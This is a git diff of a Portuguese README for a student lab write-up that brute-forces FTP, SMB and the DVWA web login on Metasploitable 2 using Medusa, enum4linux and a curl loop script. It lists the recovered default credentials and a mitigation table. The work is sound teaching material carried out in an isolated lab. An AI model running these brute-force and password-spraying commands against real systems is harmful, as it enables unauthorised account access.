@@ -1,8 +1,34 @@
-# 🔐 Ataque de Força Bruta com Medusa e Kali Linux
+<h1 align="center">🔐 Ataque de Força Bruta com Medusa e Kali Linux</h1>
 
-Projeto prático de auditoria de segurança em ambiente controlado, utilizando a ferramenta **Medusa** no **Kali Linux** contra a máquina vulnerável **Metasploitable 2**. O objetivo é simular ataques de força bruta em diferentes serviços (FTP, Web e SMB) e documentar as respectivas medidas de mitigação.
+<p align="center">
+  <img src="https://img.shields.io/badge/Kali_Linux-557C94?style=for-the-badge&logo=kalilinux&logoColor=white" alt="Kali Linux"/>
+  <img src="https://img.shields.io/badge/Medusa-Brute_Force-E63946?style=for-the-badge" alt="Medusa"/>
+  <img src="https://img.shields.io/badge/Metasploitable_2-Target-2A9D8F?style=for-the-badge" alt="Metasploitable 2"/>
+  <img src="https://img.shields.io/badge/DVWA-Web_Pentest-F4A261?style=for-the-badge" alt="DVWA"/>
+  <img src="https://img.shields.io/badge/Status-Concluído-success?style=for-the-badge" alt="Status"/>
+</p>
+
+<p align="center">
+  Projeto prático de auditoria de segurança em ambiente controlado, usando a ferramenta <b>Medusa</b> no <b>Kali Linux</b> contra a máquina vulnerável <b>Metasploitable 2</b>, simulando ataques de força bruta em FTP, Web (DVWA) e SMB, com as respectivas medidas de mitigação.
+</p>
 
 > ⚠️ **Aviso legal:** Todos os testes foram realizados em um laboratório isolado (rede host-only), montado para fins exclusivamente educacionais. Executar estas técnicas contra sistemas sem autorização é crime.
+
+---
+
+## 📊 Resumo dos Resultados
+
+| # | Cenário | Ferramenta | Serviço | Resultado |
+|:-:|---|---|---|---|
+| 1 | Reconhecimento | Nmap | Todos | ✅ 23 portas mapeadas |
+| 2 | Força Bruta | Medusa | FTP | ✅ 4 credenciais |
+| 3 | Enumeração | enum4linux | SMB | ✅ Sessão nula (sem senha) |
+| 4 | Password Spraying | Medusa | SMB | ✅ Acesso ao `ADMIN$` |
+| 5 | Força Bruta Web | curl (script) | DVWA | ✅ `admin:password` |
+| 6 | Validação | smbclient | SMB | ✅ Shares acessados |
+
+### 🧰 Ferramentas utilizadas
+`Nmap` · `Medusa` · `enum4linux` · `smbclient` · `curl` · `VirtualBox`
 
 ---
 
@@ -33,8 +59,8 @@ Projeto prático de auditoria de segurança em ambiente controlado, utilizando a
 
 | Máquina | Função | Sistema | IP |
 |---|---|---|---|
-| Kali Linux | Atacante | Kali Rolling | `[IP_DO_KALI]` |
-| Metasploitable 2 | Alvo vulnerável | Ubuntu 8.04 | `[IP_DO_ALVO]` |
+| Kali Linux | Atacante | Kali Rolling | `192.168.56.104` |
+| Metasploitable 2 | Alvo vulnerável | Ubuntu 8.04 | `192.168.56.105` |
 
 - **Virtualizador:** VirtualBox
 - **Rede:** Interna / Host-Only, isolando o laboratório da internet.
@@ -75,12 +101,21 @@ batman
 Antes de atacar, identificamos os serviços e versões expostos no alvo.
 
 ```bash
-nmap -sV [IP_DO_ALVO]
+nmap -sV -n 192.168.56.105
 ```
 
-- `-sV` → detecta os serviços e suas versões.
+- `-sV` → detecta os serviços e suas versões · `-n` → sem resolução de DNS.
 
-**Resultado:** portas abertas identificadas → `[ex.: 21/FTP, 22/SSH, 80/HTTP, 139-445/SMB]`.
+**Resultado:** diversas portas abertas, muitas rodando versões antigas e vulneráveis:
+
+| Porta | Serviço | Versão |
+|---|---|---|
+| 21/tcp | FTP | vsftpd 2.3.4 |
+| 22/tcp | SSH | OpenSSH 4.7p1 |
+| 80/tcp | HTTP | Apache 2.2.8 (hospeda o DVWA) |
+| 139,445/tcp | SMB | Samba 3.0.20 |
+| 3306/tcp | MySQL | 5.0.51a |
+| 5432/tcp | PostgreSQL | 8.3.x |
 
 ![Scan Nmap](images/01_nmap.png)
 
@@ -91,12 +126,19 @@ nmap -sV [IP_DO_ALVO]
 Ataque de força bruta ao serviço FTP (porta 21), testando combinações de usuário e senha.
 
 ```bash
-medusa -h [IP_DO_ALVO] -U wordlists/users.txt -P wordlists/pass.txt -M ftp -t 4
+medusa -h 192.168.56.105 -U wordlists/users.txt -P wordlists/pass.txt -M ftp -t 4
 ```
 
 - `-U` lista de usuários · `-P` lista de senhas · `-M ftp` módulo · `-t 4` 4 tentativas em paralelo.
 
-**Resultado:** credencial válida encontrada → `[usuario:senha]`
+**Resultado:** 4 credenciais válidas encontradas:
+
+| Usuário | Senha |
+|---|---|
+| msfadmin | msfadmin |
+| user | user |
+| postgres | postgres |
+| service | service |
 
 ![Medusa FTP](images/02_ftp.png)
 
@@ -108,18 +150,24 @@ Diferente da força bruta clássica, o **password spraying** testa **uma única 
 
 **3.1 Enumeração de usuários:**
 ```bash
-enum4linux -U [IP_DO_ALVO]
+enum4linux -U 192.168.56.105
 ```
+
+> 🔎 **Achado crítico:** o servidor permite **sessão nula** (`allows sessions using username '', password ''`), ou seja, foi possível **listar todos os usuários sem nenhuma credencial** — uma falha grave de configuração do SMB. Entre os usuários reais identificados: `msfadmin`, `user`, `postgres`, `service`, `root`, `sys`.
+
 ![Enumeração SMB](images/03_smb_enum.png)
 
 **3.2 Spraying com Medusa (módulo smbnt):**
 ```bash
-medusa -h [IP_DO_ALVO] -U wordlists/users.txt -p "msfadmin" -M smbnt -t 4
+medusa -h 192.168.56.105 -U wordlists/users.txt -p "msfadmin" -M smbnt -t 4
 ```
 
 - `-p` (minúsculo) → **uma senha só** contra todos os usuários da lista.
 
-**Resultado:** usuário(s) com a senha testada → `[usuario]`
+**Resultado:** acesso obtido com `msfadmin:msfadmin`, inclusive com permissão no compartilhamento administrativo:
+```
+ACCOUNT FOUND: [smbnt] User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+```
 
 ![Medusa SMB](images/04_smb_spray.png)
 
@@ -127,18 +175,27 @@ medusa -h [IP_DO_ALVO] -U wordlists/users.txt -p "msfadmin" -M smbnt -t 4
 
 ## 4. Força Bruta em Formulário Web (DVWA)
 
-Automação de tentativas de login no **DVWA**, hospedado no Metasploitable em `http://[IP_DO_ALVO]/dvwa/`.
+Automação de tentativas de login no módulo **Brute Force** do **DVWA**, hospedado em `http://192.168.56.105/dvwa/` (Security Level: **Low**).
 
-> 💡 Pré-requisitos: logar com `admin`/`password`, definir o **Security Level = Low** e capturar o cookie **PHPSESSID**.
-
-Para formulários web com cookie de sessão, utilizei o **Hydra** (mais indicado para esse cenário). Como o desafio é flexível, demonstrar a ferramenta certa para cada caso reforça o domínio técnico:
+Como o formulário depende de um cookie de sessão autenticado, utilizei um **script próprio com `curl`** que captura a sessão e testa cada senha da wordlist — demonstrando na prática a lógica de um ataque a formulário web:
 
 ```bash
-hydra -l admin -P wordlists/pass.txt [IP_DO_ALVO] \
-  http-get-form "/dvwa/vulnerabilities/brute/:username=^USER^&password=^PASS^&Login=Login:H=Cookie: PHPSESSID=[SEU_COOKIE]; security=low:incorrect"
+# 1. Captura o cookie de sessão e autentica como admin
+PHPSESSID=$(curl -s -i "http://192.168.56.105/dvwa/login.php" | awk -F'PHPSESSID=|;' '/Set-Cookie: PHPSESSID/{print $2; exit}')
+curl -s -b "PHPSESSID=$PHPSESSID; security=low" -d "username=admin&password=password&Login=Login" "http://192.168.56.105/dvwa/login.php" >/dev/null
+
+# 2. Testa cada senha no formulário de brute force
+for p in $(cat wordlists/pass.txt); do
+  r=$(curl -s -b "PHPSESSID=$PHPSESSID; security=low" "http://192.168.56.105/dvwa/vulnerabilities/brute/?username=admin&password=$p&Login=Login")
+  if echo "$r" | grep -qi "Welcome to the password protected area"; then
+    echo "[SUCCESS] admin : $p"
+  else
+    echo "[----]    admin : $p"
+  fi
+done
 ```
 
-**Resultado:** senha válida encontrada → `[senha]`
+**Resultado:** credencial válida encontrada → `admin:password`
 
 ![Ataque DVWA](images/05_dvwa.png)
 
@@ -146,11 +203,14 @@ hydra -l admin -P wordlists/pass.txt [IP_DO_ALVO] \
 
 ## 5. Validação dos Acessos
 
-Confirmação de que as credenciais descobertas realmente concedem acesso.
+Confirmação de que as credenciais descobertas realmente concedem acesso aos recursos.
 
 ```bash
-smbclient -L //[IP_DO_ALVO]/ -U [usuario]
+smbclient -L //192.168.56.105/ -U msfadmin%msfadmin
 ```
+
+**Resultado:** autenticação bem-sucedida, listando os compartilhamentos disponíveis (`tmp`, `opt`, `ADMIN$`, `msfadmin`...).
+
 ![Validação SMB](images/06_validacao_smb.png)
 
 > 📁 As saídas completas de cada comando estão salvas na pasta [`logs/`](logs/) como evidência.
@@ -161,18 +221,20 @@ smbclient -L //[IP_DO_ALVO]/ -U [usuario]
 
 | Vetor | Risco | Mitigação recomendada |
 |---|---|---|
-| **Geral** | Senhas fracas e previsíveis | Política de senhas fortes (tamanho mínimo, complexidade, troca periódica) |
+| **Geral** | Senhas fracas e padrão | Política de senhas fortes (tamanho mínimo, complexidade, troca periódica) |
 | **Geral** | Tentativas ilimitadas de login | Bloqueio de conta após N tentativas (*account lockout*) e *rate limiting* |
 | **FTP** | Tráfego e credenciais em texto puro | Substituir FTP por **SFTP/FTPS**; desativar login anônimo |
-| **Web (DVWA)** | Ausência de proteção no login | **CAPTCHA**, autenticação multifator (MFA) e *delay* progressivo entre tentativas |
-| **SMB** | Enumeração de usuários e spraying | Desativar SMBv1; restringir acesso por firewall; monitorar logins falhos; MFA |
+| **Web (DVWA)** | Ausência de proteção no login | **CAPTCHA**, autenticação multifator (MFA), token anti-CSRF e *delay* progressivo |
+| **SMB** | Sessão nula e password spraying | Desativar sessão nula e SMBv1; restringir por firewall; monitorar logins falhos; MFA |
 | **Monitoramento** | Ataques passam despercebidos | Centralizar logs (SIEM) e criar alertas para picos de falha de autenticação |
 
 ---
 
 ## ✅ Conclusão
 
-`[Escreva aqui 2–3 frases com o que você aprendeu: como serviços mal configurados e senhas fracas abrem portas, e por que a combinação de política de senhas + bloqueio de tentativas + MFA é tão eficaz contra força bruta.]`
+O laboratório evidenciou como serviços legados e senhas padrão/fracas comprometem a autenticação. O **FTP** entregou quatro contas válidas; o **SMB** permitia sessão nula (enumeração sem credenciais) e caiu a um único **password spraying**, concedendo acesso administrativo; e o formulário web do **DVWA**, sem qualquer proteção, cedeu à força bruta automatizada.
+
+Ficou claro que nenhuma dessas falhas depende de técnicas avançadas — todas exploram configuração fraca. As defesas mais eficazes são a combinação de **política de senhas fortes**, **bloqueio de tentativas**, **MFA** e a **desativação de protocolos legados** (SMBv1, FTP em texto puro), somadas a monitoramento ativo dos logs de autenticação.
 
 ---
 
@@ -186,4 +248,5 @@ smbclient -L //[IP_DO_ALVO]/ -U [usuario]
 ---
 
 > Projeto desenvolvido por **Edison Trajano (MisterHk)** como parte do desafio da **DIO (Digital Innovation One)**.
-🤖 Documentação estruturada com o apoio do Claude (Anthropic).
+>
+> 🤖 Documentação estruturada com o apoio do **Claude (Anthropic)**.
